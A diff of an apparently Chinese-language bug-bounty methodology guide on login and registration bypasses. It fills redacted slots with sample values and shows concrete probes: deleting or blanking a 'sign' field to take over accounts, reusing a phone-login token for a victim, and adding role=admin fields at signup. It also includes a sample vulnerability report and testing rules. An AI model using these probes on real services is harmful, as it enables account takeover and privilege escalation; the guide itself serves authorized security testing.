@@ -70,12 +70,12 @@ POST /api/login HTTP/1.1
 
 ```http
 POST /api/login HTTP/1.1
-{"phone":"<PHONE-REDACTED>","sign":"abc..."}
+{"phone":"13888888888","sign":"abc..."}
 
 # 删 sign  或  sign="null"  或  sign=""
-{"phone":"<PHONE-REDACTED>"}                    → 200 接管
-{"phone":"<PHONE-REDACTED>","sign":""}          → 200 接管
-{"phone":"<PHONE-REDACTED>","sign":"00000000"}  → 200 接管（哈希校验关闭）
+{"phone":"13888888888"}                    → 200 接管
+{"phone":"13888888888","sign":""}          → 200 接管
+{"phone":"13888888888","sign":"00000000"}  → 200 接管（哈希校验关闭）
 ```
 
 **探针**：删除 / 置空 / 全 0 替换 sign 字段。
@@ -84,8 +84,8 @@ POST /api/login HTTP/1.1
 #### 形态 D：手机一键登录绑定缺陷
 
 ```
-1. 自有手机 <PHONE-REDACTED> 收到 token_a
-2. 直接拿 token_a 调 /api/loginByToken?token=<REDACTED>
+1. 自有手机 13888888888 收到 token_a
+2. 直接拿 token_a 调 /api/loginByToken?token=token_a&phone=victim
    → 服务端只看 token_a 有效性，不校验 token_a 是否绑定 victim
 ```
 
@@ -116,7 +116,7 @@ X-Original-User: admin
 [P0][未授权 → 接管任意账号] /api/login sign 字段空值绕过
 
 复现：
-1. POST /api/login {"phone":"<PHONE-REDACTED>","sign":"abc"} → 收到 token_self
+1. POST /api/login {"phone":"13888888888","sign":"abc"} → 收到 token_self
 2. POST /api/login {"phone":"victim_phone","sign":""}    → 直接收到 victim 的 token
 3. 用 token 调 /api/userInfo → 返回 victim 资料
 
@@ -135,7 +135,7 @@ CVSS 9.8（AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H）。
 | 绕过类型 | 探针 | 效果 |
 |---------|------|------|
 | 跳过邀请码 | 抓注册包，删 `inviteCode` 字段 | 强行入站 |
-| 邮箱白名单绕过 | `<EMAIL-REDACTED>` / `<EMAIL-REDACTED>` / IDN 同形字 | 冒充内部员工 |
+| 邮箱白名单绕过 | `attacker@victim.com.attacker.com` / `attacker+@victim.com` / IDN 同形字 | 冒充内部员工 |
 | 手机短信跳过 | 抓"输入手机号→发码"和"提交注册"两包，注册包里直接构造 `verified=true` | 虚假手机号注册 |
 | 直接调 `setRole` | 注册后立即调 `/api/profile/update {"role":"admin"}` | 注册即管理员 |
 | 注册时附加 admin 字段 | `POST /register {"username":"x","password":"y","role":"admin","is_admin":true,"level":9}` | 注册即管理员 |
@@ -435,7 +435,7 @@ CVSS：`AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H = 8.8` — 接近 RCE。
 - **禁**：用任意账号登录别人真实账号去看数据。永远用研究员注册的两个测试号互测。
 - **禁**：任意删除真实数据。即使接口允许。
 - **禁**：任意操作里发起真实退款/转账。证明到"接口返回 success"即停，立即联系厂方 / SRC 客服核实是否需要回滚。
-- **禁**：任意用户注册时使用 `<EMAIL-REDACTED>` 这类高权限账号——用研究员自己的邮箱后缀（hunter+1@yourdomain）。
+- **禁**：任意用户注册时使用 `admin@victim.com` 这类高权限账号——用研究员自己的邮箱后缀（hunter+1@yourdomain）。
 - **禁**：任意修改全站公告 / 邮件模板。改一次会被运营立刻发现，且影响真实用户。证明"接口能调通 + 200"即停。
 
 ---
